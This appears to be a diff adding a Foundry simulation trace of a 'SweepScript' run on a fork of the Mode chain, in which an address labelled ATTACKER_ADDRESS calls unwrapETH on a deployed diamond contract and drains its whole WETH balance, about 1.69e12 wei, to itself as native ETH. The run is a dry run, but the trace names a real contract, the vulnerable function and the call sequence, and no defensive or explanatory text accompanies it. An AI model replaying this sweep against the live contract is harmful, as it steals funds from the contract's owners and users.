@@ -1,0 +1,42 @@
+PREFLIGHT OK chain=34443 block=48989663 gasPrice=1000252 diamond=0x37Cb37b752DBDcd08A872e7dfec256A216C7144C codeBytes=935
+DRY-RUN mode (no --broadcast). Simulating on fork; no tx will be sent.
+No files changed, compilation skipped
+Traces:
+  [83846] SweepScript::run()
+    ├─ [0] VM::envOr("DRY_RUN", true) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::envOr("ATTACKER_ADDRESS", 0x000000000000000000000000000000000000a11c) [staticcall]
+    │   └─ ← [Return] <env var value>
+    ├─ [0] VM::startPrank(0x000000000000000000000000000000000000a11c)
+    │   └─ ← [Return]
+    ├─ [2457] 0x4200000000000000000000000000000000000006::balanceOf(0x37Cb37b752DBDcd08A872e7dfec256A216C7144C) [staticcall]
+    │   └─ ← [Return] 1691126418997 [1.691e12]
+    ├─ [0] console::log("Mode diamond WETH wei", 1691126418997 [1.691e12]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [54184] 0x37Cb37b752DBDcd08A872e7dfec256A216C7144C::unwrapETH(1691126418997 [1.691e12], 0x000000000000000000000000000000000000a11c, SHA-256: [0x0000000000000000000000000000000000000002])
+    │   ├─ [27578] 0x937Ae29103C7FfD01FbbeBdDeeB3577A55d04d4d::unwrapETH(1691126418997 [1.691e12], 0x000000000000000000000000000000000000a11c, SHA-256: [0x0000000000000000000000000000000000000002]) [delegatecall]
+    │   │   ├─ [2457] 0x4200000000000000000000000000000000000006::balanceOf(0x37Cb37b752DBDcd08A872e7dfec256A216C7144C) [staticcall]
+    │   │   │   └─ ← [Return] 1691126418997 [1.691e12]
+    │   │   ├─ [11943] 0x4200000000000000000000000000000000000006::withdraw(1691126418997 [1.691e12])
+    │   │   │   ├─ [79] 0x37Cb37b752DBDcd08A872e7dfec256A216C7144C::receive{value: 1691126418997}()
+    │   │   │   │   └─ ← [Stop]
+    │   │   │   ├─ emit Withdrawal(param0: 0x37Cb37b752DBDcd08A872e7dfec256A216C7144C, param1: 1691126418997 [1.691e12])
+    │   │   │   └─ ← [Stop]
+    │   │   ├─ [0] 0x000000000000000000000000000000000000a11c::receive{value: 1691126418997}()
+    │   │   │   └─ ← [Stop]
+    │   │   └─ ← [Return] 0x4200000000000000000000000000000000000006, 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE, 1691126418997 [1.691e12]
+    │   └─ ← [Return] 0x4200000000000000000000000000000000000006, 0xEeeeeEeeeEeEeeEeEeEeeEEEeeeeEeeeeeeeEEeE, 1691126418997 [1.691e12]
+    ├─ [0] console::log("Mode unwrap native wei", 1691126418997 [1.691e12]) [staticcall]
+    │   └─ ← [Stop]
+    ├─ [2457] 0x4200000000000000000000000000000000000006::balanceOf(0x37Cb37b752DBDcd08A872e7dfec256A216C7144C) [staticcall]
+    │   └─ ← [Return] 0
+    ├─ [0] VM::stopPrank()
+    │   └─ ← [Return]
+    └─ ← [Stop]
+
+
+Script ran successfully.
+
+== Logs ==
+  Mode diamond WETH wei 1691126418997
+  Mode unwrap native wei 1691126418997
